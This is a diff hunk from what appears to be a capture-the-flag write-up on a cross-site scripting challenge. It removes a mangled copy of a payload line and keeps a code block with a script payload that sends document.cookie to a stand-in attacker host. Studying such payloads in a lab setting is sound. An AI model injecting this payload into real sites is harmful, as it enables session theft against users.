@@ -409,7 +409,6 @@ server.py logic is simple tho . Route `/` is what the bot hits first when it vis
 
 The interesting part is why we still escape the payload when the regex is already `[object Object]`
 
-<SCRIPT>location.href="[https://attacker/flag?c=](https://attacker/flag?c= "https://attacker/flag?c=")"+document.cookie</SCRIPT>
 ``` javascript
 <SCRIPT>location.href="https://attacker/flag?c="+document.cookie</SCRIPT>
 ```
